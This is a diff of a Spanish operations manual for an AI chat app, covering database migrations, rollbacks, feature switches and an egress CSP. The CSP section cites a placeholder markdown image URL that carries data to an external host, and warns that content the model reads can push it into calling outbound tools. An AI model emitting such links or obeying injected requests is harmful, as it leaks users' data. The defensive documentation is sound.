@@ -1,4 +1,4 @@
-<!-- i18n: source=docs/operations.md source-hash=59070b8b7354af025c1896ea0fadeeebabab0898 status=machine -->
+<!-- i18n: source=docs/operations.md source-hash=e7173b4550ee046d023fe571df1f1f4ef28c016a status=current -->
 # Operación de AI Prism
 
 [English](../operations.md) · [Português (Brasil)](../pt-BR/operations.md) · **Español**
@@ -408,6 +408,9 @@ AI_PRISM_TARGET=prod ./deploy.sh <PROFILE>
 ejecución fallida). Los PR de funcionalidades no incluyen `client/dist` ni `server-dist` en el
 commit; los PR de release los regeneran y los incluyen.
 
+El gate de release ejecuta `databricks bundle plan -o json` con Databricks CLI ≥ 1.20 (el único motor es el direct), no solo
+`bundle validate`: validate no planifica, así que aprueba configuraciones que fallan al desplegar.
+
 <!-- i18n: code-translated en=19a229b432d5 -->
 ```bash
 # valida la configuración (no crea nada)
@@ -496,6 +499,8 @@ server/migrations/NNNN_<nombre>.down.sql   su rollback (obligatorio)
 
 La tabla `schema_migrations(version, name, checksum, applied_at)` registra lo que ya se
 aplicó. La versión `0001_baseline` es exactamente el schema que la 1.4 creaba al arrancar.
+
+**La numeración tiene huecos intencionales.** Las versiones `0004`, `0013`, `0022` y `0023` no existen (se reservaron y nunca se publicaron), así que `0001`..`0030` son **26 migraciones**, no 30. Ver 26 filas en `schema_migrations` tras una instalación nueva es correcto, no un fallo.
 
 **Al arrancar (automático).** La primera petición de cada proceso ejecuta `ensureSchema`,
 que aplica las migraciones pendientes en orden. Cada una corre en una transacción junto con
@@ -608,6 +613,41 @@ mientras se construye**: segundos al volumen actual. Si el registro es grande, d
 tranquila. El rollback es `node scripts/migrate.mjs down --to 0009`: elimina la política y el índice y no
 toca los datos. Solo `server/db/adminUsage.ts` lee el registro con la flag de admin, y devuelve agregados.
 
+**`0030_live_sharing` (compartir en vivo, lado del servidor).** Convierte las políticas en vivo dormidas de la 0027 en una función que anda. Agrega `aip_sharing_max_rank()` (el `sharing.maxRole` del admin, leído en cada comando; un valor ausente o inválido vale `manage`) y reemplaza tres funciones de la 0027 (`aip_share_rank`, `aip_my_live_session_ids`, `aip_my_live_artifact_ids`) para que todo rank que calculan quede limitado por él; agrega dos políticas de UPDATE llamadas `aips_live_post_update` (en `chat_sessions` para rank en vivo 2, y en `chat_messages` para rank en vivo 2 sobre las filas que envió quien llama: cada turno escribe `variant_group`, `updated_at` y `chart_candidates` por ellas); y reemplaza `aipj_session_guard` por la lista de columnas por rank (edit: `updated_at`, `chart_candidates`; manage suma `title`, `system_prompt`, `model`, `enabled_tools`; solo el creador cambia `user_email`, `project_id`, `ephemeral`, `embedding`) y por un freno: una conversación con un compartido en vivo válido no puede moverse a un proyecto. El modo en vivo sigue **apagado** hasta que un admin ponga `sharing.live` en `on`. Su `down` quita las dos políticas por nombre exacto, restaura los cuerpos de las funciones y del guard de la 0027, quita `aip_sharing_max_rank()` y no borra datos; después de él el turno de un editor en vivo deja de guardarse, así que apague el modo en vivo antes (`sharing.live: off`). **Residuo:** el candado de turno por conversación (`server/turnLock.ts`) vive solo en el proceso: con más de una instancia de la app, dos personas pueden iniciar un turno en la misma conversación a la vez; ambos se guardan, en orden, y no se pierde nada.
+
+**`0029_share_owner_admin` (experiencia de compartir snapshots).** Quien creó una conversación ahora ve y revoca un snapshot suyo hecho por un gerente del proyecto (`aips_source_owner_read`, `aips_source_owner_revoke`; esa persona no cambia nada más, y el `aips_share_guard` ahora deja que solo quien creó el propio enlace cambie su vigencia). La tarjeta de compartir del administrador lee y revoca enlaces mediante dos funciones SECURITY DEFINER, `aip_admin_list_shares` (solo metadatos: sin título, sin token, sin snapshot) y `aip_admin_revoke_share` (escribe solo `revoked_at`), ambas condicionadas a la flag de admin de la transacción (`app.is_admin`, definida solo después de la comprobación de admin de la app); a propósito **no hay política de admin sobre `shares`**, porque una política no puede ocultar la columna del snapshot. La `aipa_share_audit_insert` se reemplaza con una única rama añadida: quien creó la conversación puede registrar su propia acción `share.revoke` sobre la copia de un gerente, y ninguna otra acción `share.*` sobre ella (las demás acciones conservan el predicado de la 0027, así que no puede falsificar un `share.create` ni un `share.view` de un compartido ajeno). Solo DDL, sin datos. Su `down` elimina las dos políticas y las dos funciones por los nombres exactos y devuelve el guard y la política de auditoría a los cuerpos de la 0027: después, quien creó la conversación ya no ve el snapshot de un gerente y la tarjeta de admin no tiene a qué llamar. Rollback: `node scripts/migrate.mjs down --to 28`.
+
+**`0027_shares` (núcleo de compartir y snapshot).** Crea `shares` y `share_recipients`, seis funciones `aip_*`, las políticas `aips_*`, cuatro triggers, y una política de INSERT en `admin_audit` (`aipa_share_audit_insert`), y reemplaza el cuerpo de `aipj_session_guard`. La traba de borrado de artefactos (`aips_session_owner_delete`, `aips_owner_delete_gate`) es de la `0026_artifact_audit` y no se toca. Su `down` elimina todo eso (por los nombres exactos que creó), **borra todos los enlaces y todos los snapshots** (y con ellos cualquier acceso en vivo, cuando el modo en vivo exista) y devuelve `aipj_session_guard` al cuerpo de la 0005; las filas `share.*` ya escritas en `admin_audit` se quedan. Las copias de los destinatarios ("Fazer minha cópia") se quedan, porque son conversaciones comunes. No hace falta nada antes: `migrate.mjs down --to 26` deshace solo ella; las políticas y el trigger de la 0026 se quedan.
+
+**`0026_artifact_audit` (pestaña Artefactos).** El dueño de un artefacto es quien creó el chat de origen, sea quien sea el autor. Añade `aips_session_owner_delete` (una política permisiva de DELETE en las cuatro tablas de artefactos, para que el creador del chat borre el artefacto de otro miembro) y `aips_owner_delete_gate` (su gemela RESTRICTIVA: solo el creador del chat borra, incluso con SQL del rol de la app; el borrado del propio chat se propaga en cascada igualmente), un trigger `AFTER DELETE` (`aipa_artifact_deleted`, SECURITY DEFINER, search_path fijo) que escribe la fila `artifact.delete` de `admin_audit` para un borrado que realmente ocurrió, en la misma transacción (destino `artifact:<tipo>:<id>`, sin detalles), y la política `aipa_artifact_audit_insert`, que solo admite esa fila desde dentro del trigger, de modo que el rol de la app no puede escribir una por su cuenta. El actor de la auditoría se deriva siempre de `app.user_email` con el hash sin clave; nada de lo que fije quien llama llega a él (la forma con clave `h2:` de otras filas de auditoría no se usa en este evento). Solo DDL, sin datos y sin bloqueo más allá de las políticas y los triggers. El rollback es `node scripts/migrate.mjs down --to <versión anterior>`: elimina el trigger, la función y las políticas, incluida la compuerta (después solo el autor borra un artefacto otra vez) y conserva las filas `artifact.delete` ya escritas (la tabla es solo de inserción).
+
+**`0020_sharing_hardening` (endurecimiento de los proyectos, D84).** Cambia la clave de `chat_genie_conversations` a
+(sesión, space, usuario), añade las columnas de seed y los índices de la pestaña de artefactos (`CREATE INDEX` simple: tardan
+segundos y bloquean brevemente las escrituras en esas cuatro tablas) y una política de INSERT en `admin_audit`
+(`aipa_project_audit_insert`) para que un miembro escriba las filas `project.*` de su propia mutación. La clave primaria antigua
+`(session_id, space_id)` no admite las filas de varios usuarios para el mismo space (la tabla no tiene clave primaria después de la
+0020, solo el índice único por expresión; no añadas una), así que el `down` de la 0020 se niega mientras existan esas filas.
+
+El destino del rollback es 19 y deshace **todas** las migraciones aplicadas por encima de 19, de la más nueva a la más antigua, cada
+una en su propia transacción: no se detiene en la 0020. Hoy son `0030_live_sharing`, `0029_share_owner_admin`, `0028_uc_skill_prefs` (borra los modos de skills de UC de cada usuario y el registro de qué skill de UC guio cada respuesta), `0027_shares`, `0026_artifact_audit`, `0024_ds_owner_edits_global`, `0021_artifact_concurrency` y
+`0020_sharing_hardening`; en 2.0.0 incluye también cualquier migración posterior. La `0019_model_removed` y todo lo anterior se
+quedan. Las migraciones más nuevas se deshacen **antes** de que el runner llegue a la 0020, así que, si la 0020 se niega después,
+ya no están: comprueba la precondición antes y empieza el rollback solo cuando se cumpla.
+
+1. Comprueba, solo lectura, con la identidad que ejecuta `migrate.mjs` (el `down` de la 0020 hace la misma comprobación):
+
+   ```sql
+   SELECT session_id, space_id, count(*) AS conversations
+     FROM ai_prism.chat_genie_conversations
+    GROUP BY session_id, space_id
+   HAVING count(*) > 1;
+   ```
+
+   Sin filas: pasa al paso 3. Con filas: haz antes el paso 2.
+2. Como propietario, fuera de horario: `node scripts/migrate.mjs dedupe-genie-conversations`. Conserva una fila por (chat, space), primero la del creador del chat y, si no, la actualizada más recientemente; imprime solo conteos y es idempotente (si dudas, ejecútalo otra vez). Toma un lock `ACCESS EXCLUSIVE` en `chat_genie_conversations` y `chat_sessions` hasta el commit. Las filas que elimina son solo ids de hilo de Genie: el siguiente turno de ese usuario abre una conversación Genie nueva.
+3. `node scripts/migrate.mjs down --to 19 --yes`. Las filas `project.*` ya escritas en `admin_audit` se quedan (la tabla es de solo inserción).
+4. Recuperación, solo si el paso 3 aún se detiene en la 0020 (un segundo usuario escribió una conversación Genie después de la comprobación): las migraciones más nuevas que la 0020 ya están deshechas y, sin la `0024_ds_owner_edits_global`, la guarda de alcance de design systems que instaló también se ha ido. No dejes la base así: ejecuta `node scripts/migrate.mjs up`, que las reaplica (la 0020 sigue aplicada), y repite desde el paso 1.
+
 ### 6.5 Tokens y Lakebase
 
 | Síntoma (log o respuesta) | Causa probable | Acción |
@@ -713,8 +753,12 @@ Los admins definen dos ajustes de la organización con `PUT /api/admin/settings`
   Un valor vacío lo elimina. Las demás instancias de la app ven el cambio en menos de un
   minuto.
 
-**El barrido** (`server/retention.ts`) comprueba cada hora, empezando 5 minutos después del
-arranque, y se ejecuta como máximo una vez al día entre todas las instancias. Se ejecuta
+**El barrido** (`server/retention.ts`) no tiene temporizador, así que una app inactiva nunca despierta
+su base de datos: la primera solicitud autenticada después de una hora inicia la ronda de
+mantenimiento en segundo plano (`server/maintenance.ts`; los barridos de retención, de chats
+temporales, de recursos compartidos y de turnos), nunca en el camino de esa solicitud, y un sello
+guardado más un advisory lock hacen que N instancias inicien una sola ronda. El barrido de retención
+en sí se ejecuta como máximo una vez al día entre todas las instancias. `RETENTION_SWEEP=off` apaga la ronda. Se ejecuta
 dentro de un `pg_try_advisory_xact_lock`: si una segunda instancia lo intenta mientras otra
 lo ejecuta, lo omite y registra `retention sweep: skipped (locked)`. Cada ejecución registra
 una línea con sus conteos, por ejemplo `retention sweep: done sessions=12 users=3 images=4
@@ -1045,6 +1089,81 @@ conexión"). Visto en vivo; el permiso lo resolvió.
 ni el desenlace "sale apagado porque el gateway no reenvía" ni el origen de sandbox dedicado. La función sigue saliendo apagada
 por defecto, como se diseñó. Lo que esta verificación no cubrió: capturar una View en un turno de chat real (exige un servicio
 con credencial por usuario o con la identidad Databricks de quien llama) y la View ejecutando su puente dentro de una conversación real.
+
+---
+
+### 6.17 CSP de salida (2.0.0): permitir un origen, interruptor de emergencia, leer los logs
+
+Desde la 2.0.0 el navegador carga imágenes, fuentes, estilos, medios, conexiones y frames solo desde la propia app (más `data:` y `blob:`). Un texto que el modelo o una herramienta escribe en una respuesta, documento o deck (`![x](https://host/p.png?d=<datos>)`) ya no puede hacer que el navegador llame a un host externo sin ningún clic. Las versiones anteriores a la 2.0.0 no tienen esta protección: la respuesta a "¿estamos expuestos?" es **actualizar a la 2.0.0**.
+
+**Permitir un origen (un design system que de verdad usa una fuente o imagen remota).**
+- **Tarjeta de admin, sin nuevo deploy:** Configuración > Administradores > *Orígenes externos de recursos*. Agregue un origen `https://host[:puerto]` (sin comodín, ruta, dirección IP ni host de Databricks) y guarde. El cambio llega a todas las réplicas en unos 15 s y vale para las páginas cargadas después. Cada cambio queda en la traza de auditoría de admin (`egress.settings`).
+- **`app.yaml`, para infraestructura como código:** `EXTERNAL_ASSET_ORIGINS` (orígenes separados por espacio o coma). Es un piso: la tarjeta suma a él y no puede quitarlo. Una entrada inválida se descarta, nunca se emite.
+- Un origen permitido abre **solo** `img-src`, `font-src` y `style-src`. Nunca abre `connect-src`, `media-src`, `frame-src`, `default-src` ni `script-src`. Todo lo que un origen permitido recibe en una URL puede leerlo quien lo opera; agregue solo hosts que su organización controla, nunca alojamiento compartido ni servicios de formularios o de scripts. Un design system que necesita una biblioteca de scripts debe incluirla en el zip.
+
+**Interruptor de emergencia.** `CSP_EGRESS=report` en el `env` de `app.yaml` y redeploy **del mismo build** (sin rebuild; el `config.env` del bundle no llega a la app). El valor debe ser exactamente `report`: cualquier otro (`Report`, `report `, un error de tipeo) mantiene la CSP aplicada y escribe un aviso al arrancar. Quita solo la parte del navegador: las directivas de salida y de script salen del header aplicado y la política Report-Only sigue vigilando. **No** apaga las demás capas, que siguen activas: el marcador de imagen externa en el chat y los documentos, el sanitizador de decks (al guardar y al leer), la regla de URL de `web_fetch` y la regla del prompt de sistema. Úselo por poco tiempo, corrija la causa (normalmente un origen por permitir) y quítelo.
+
+**Leer los logs** (`databricks apps logs <app> -p <PROFILE>`; cada línea es un objeto JSON, vea el [§2](#2-logs)):
+
+```bash
+# el navegador bloqueó una carga (enforce) o la habría bloqueado (report): solo directiva y origen, nunca ruta ni query
+grep -o '{"ts".*}' app.log | jq -r 'select(.msg | startswith("csp report:")) | .msg | sub("^csp report: "; "") | fromjson | [.disposition, .directive, .blocked, (.document // "")] | @tsv' | sort | uniq -c | sort -rn
+
+# el servidor quitó o rechazó una referencia externa: superficie, tipo y host
+grep -o '{"ts".*}' app.log | jq -r 'select(.msg | contains("egress_blocked")) | .msg | fromjson | [.surface, .kind, (.hosts | join(","))] | @tsv' | sort | uniq -c | sort -rn
+```
+
+- `csp_violation` (`csp report: {...}`): `directive` (`img-src`, `font-src`, `style-src`, `script-src`...), `blocked` (el origen, o `inline`, `eval`, `data`, `blob`; recortado a 120 caracteres, así que un origen muy largo puede quedar cortado, sin marcador), `document` opcional (`about:srcdoc` para un frame) y `disposition` (`enforce` o `report`). Hay un límite por usuario (`CSP_REPORT_PER_MIN`, por defecto 60). Un origen `blocked` recurrente de un design system es la señal para permitirlo; un host desconocido que aparece justo después de un turno del modelo es el intento que esta versión detiene.
+- `egress_blocked`: `surface` (`answer`, `deck`, `document`, `web_fetch`), `kind` (`image`, `link`, `css`, `handler`, `url`), `hosts` (solo nombres de host), `count`, `route` y `truncated` cuando se alcanzó un tope de tamaño. Hay un límite por usuario (`EGRESS_LOG_PER_MIN`, por defecto 60; `0` = sin límite). `request_id` y `user_hash` vienen de la solicitud, así que la línea se liga al turno sin llevar el contenido.
+
+**Argumentos de herramientas (lo que la regla del navegador no cubre).** La CSP protege el navegador. Una herramienta corre en el servidor y puede enviar lo que el modelo le da:
+- Mantenga restrictiva la **política de red serverless** del workspace, para que la herramienta Python (función de UC) no tenga red de salida. La app no puede verificarlo por usted.
+- Revise qué **herramientas MCP externas** pueden escribir o publicar (enviar un mensaje, crear un ticket, mandar un correo, subir un archivo) y desactive las que no hagan falta (las conexiones MCP y la política de herramientas en Configuración). Un contenido que el modelo leyó puede pedirle que las llame.
+- La **búsqueda web** envía la consulta al proveedor que el admin eligió ([web-search.md](web-search.md)). `web_fetch` solo abre una URL que un usuario escribió o que un resultado de `web_search`/`web_fetch` listó; otros resultados de herramientas (Genie, MCP, archivos) no cuentan.
+
+**Residual conocido.** Un script en línea en un frame aislado (tarjetas de design system, slides) todavía puede abrir una conexión WebRTC (un paquete STUN llegó a un listener de loopback en una sonda con Chromium). La navegación del frame hacia un host externo la bloquea `frame-src`. Cerrar WebRTC exige esos frames en su propio origen y política (previsto para la 2.x).
+
+### 6.18 Enrutador de intención (2.0.0): `INTENT_ROUTER` y el endpoint OpenJev
+
+El turno decide de qué trata (presentación, documento, hoja de cálculo, imagen, datos de la empresa) con un clasificador Haiku en los turnos que las regex no pueden leer ([web-search.md](web-search.md) y la política de herramientas no cambian). El enrutador también puede consultar a OpenJev (Qwen3.5 4B en System One), un modelo pequeño de decisión que responde preguntas de sí/no en una sola solicitud por lotes (unos 0,3 s, unos US$ 0,04 por 1.000 turnos).
+
+| Variable | Valores | Efecto |
+|---|---|---|
+| `INTENT_ROUTER` | `race` (predeterminado), `shadow`, `haiku` | `race`: los dos salen juntos; cuando OpenJev está seguro, sus reglas deciden y la solicitud a Haiku se aborta, si no decide Haiku; si los dos fallan, deciden las regex. `shadow`: Haiku sigue decidiendo; OpenJev corre en paralelo, nunca se espera y solo escribe el evento de telemetría `intent_router`. `haiku`: solo el clasificador Haiku, como antes (la reversión). Cualquier otro valor equivale a `haiku`. |
+| `INTENT_OPENJEV_ENDPOINT` | predeterminado `system.ai.openjev-qwen35-4b` | El modelo System One que usan `shadow` y `race`. Un valor vacío apaga OpenJev. Si el workspace no tiene el endpoint (HTTP 404), el enrutador registra una línea `intent router: OpenJev endpoint not found`, usa Haiku y reintenta pasados 10 minutos. |
+
+`race` es el predeterminado, así que una instalación nueva funciona sin configurar nada (re-score offline en 40 ítems held-out: race 40/40, igual que Haiku, recall de presentación en pedidos multi-ruta 7/7). Para revertir, defina `INTENT_ROUTER=haiku` en el `env` de `app.yaml` (la línea comentada ya está) y haga el redeploy del mismo build; no hay migración, y eso es todo el rollback.
+
+- **Los fallos se registran:** un error HTTP, timeout, error de red o respuesta ilegible de OpenJev escribe un aviso `intent router: OpenJev <tipo>; the Haiku classifier decides this turn` por tipo cada 10 minutos (nunca el mensaje), y el turno sigue con Haiku.
+- **Lo que nunca hace:** quitar una herramienta habilitada o la búsqueda web. El veredicto de OpenJev sobre herramientas y web es una pista escrita en la telemetría, nada más.
+- **Ledger:** cada llamada a OpenJev es una fila `intent_openjev` (entrada US$ 0,042 por 1M de tokens, salida 0). El modelo no es de chat y nunca aparece en el selector. La llamada no lleva `usage_context`, así que no entra en el alcance por app del dashboard de costos.
+- **Telemetría:** un span `intent_router` por turno clasificado, con `mode`, `gate`, `regex`, `haiku`, `openjev_probs`, `resolved`, `confident`, `chosen_source` (`openjev`, `haiku` o `regex`), `ms_openjev`, `ms_haiku`, `haiku_empty`. Lleva solo probabilidades y decisiones, nunca el texto del mensaje.
+- **Antes de que `race` sea el predeterminado:** compare `resolved` con `haiku` en shadow (concordancia en las políticas de artefacto, proporción de turnos `confident`, p95 de `ms_openjev`).
+
+### 6.19 Generación de imágenes: interruptor general y el conjunto habilitado
+
+El modelo de imagen de un turno es siempre uno que el admin habilitó (Configuración → modelos): la elección del cliente, si no la guardada del usuario, si no el predeterminado de la organización (`databricks-gemini-3-1-flash-image`), si no el primero habilitado; un id deshabilitado nunca llega al gateway. Cuando el cliente indica un modelo de imagen que ya no está habilitado (selector desactualizado), el turno no falla: usa el respaldo de arriba y añade una línea corta a la respuesta (`El modelo de imagen X ya no está disponible; usé Y.`, enviada también como evento `notice`; X solo aparece cuando el id pedido es un modelo del catálogo, si no la línea dice "el modelo de imagen solicitado", así que ningún texto de la solicitud llega a la respuesta guardada; un `imageModel` que no sea texto o sea demasiado largo se ignora) en chat, continuar y regenerar. Si el admin deshabilita todos los modelos de imagen, la generación de imágenes queda apagada (sin respaldo curado); un fallo al leer el catálogo tampoco ofrece modelo de imagen en ese turno. `PUT /api/image-models/selected` responde 400 para un id fuera del conjunto habilitado.
+
+`IMAGE_GENERATION=off` (literal exacto, en el `env` de `app.yaml`; se lee en cada solicitud) apaga la generación de imágenes: la tool `generate_image` no se ofrece y `GET /api/image-models` devuelve una lista vacía. Cualquier otro valor, o ausente, la deja encendida.
+
+### 6.20 Exportación del resultado completo de Genie: `GENIE_FULL_EXPORT` y la verificación P1b
+
+"Descargar el resultado completo (CSV)" de una respuesta de Genie One vuelve a ejecutar el SQL que Genie ejecutó, como la persona que hace clic, y transmite el resultado entero (la propia Genie solo entrega a la app 50 filas de muestra). Sale **apagada**: ni `app.yaml` ni el bundle la definen, así que un nuevo deploy no la ofrece hasta que un operador lo decida.
+
+`GENIE_FULL_EXPORT=on` (literal exacto `on`, sin espacios en los extremos, cualquier capitalización, en el `env` de `app.yaml`, luego republique: se lee en cada solicitud) la enciende. Ausente, vacío, `off` o cualquier otro valor la deja apagada: las cuatro rutas de exportación responden 404 como si no existieran, y el payload de los mensajes no trae `exportRefs`, así que el cliente no tiene nada que mostrar. Exige que el usuario tenga CAN USE en el warehouse `SQL_WAREHOUSE_ID` y SELECT en las tablas de la consulta; `GENIE_EXPORT_MAX_BYTES` solo puede bajar el techo de 1 GiB.
+
+El statement corre con el token del usuario cambiado por el scope de solo lectura `sql:restricted-query` en `/oidc/v1/token`. El cambio se midió con un token OAuth de usuario, **no** con el token on-behalf-of de una app desplegada, así que compruébelo una vez en el deploy real (P1b) antes de dejar la función encendida:
+
+1. Haga el deploy con `GENIE_FULL_EXPORT=on`, pregunte a Genie One algo que devuelva una tabla e inicie una exportación (`POST /api/sessions/:id/messages/:messageId/tool-calls/:callId/full-export`).
+2. Lea la respuesta y el log:
+
+| Resultado | Significado | Acción |
+|---|---|---|
+| `202`, luego el estado pasa a `ready` y el archivo se descarga | El workspace acepta el token on-behalf-of de la app para `sql:restricted-query`. | Déjela encendida. |
+| `503` `readonly_unavailable`, y la línea de log `genie_readonly_exchange_failed` con el estado HTTP y el código de error OAuth | El cambio fue rechazado. No se envió ningún statement (nunca hay retorno al token propio del usuario). | Vuelva `GENIE_FULL_EXPORT` a `off` y republique; "Abrir na Genie" sigue. Informe el estado y el código de error OAuth. |
+| `409` `not_exportable` | La respuesta no tiene qué exportar (el statement de Genie no tuvo éxito, o no es una consulta única), o Databricks rechazó el statement en su sesión de solo lectura. | Ninguna: esperado para esa respuesta. |
+
+La línea de log lleva solo el motivo, el estado HTTP y el código de error OAuth, nunca un token. Para apagar la exportación en cualquier momento, quite la variable o use `off`, y republique.
 
 ---
 
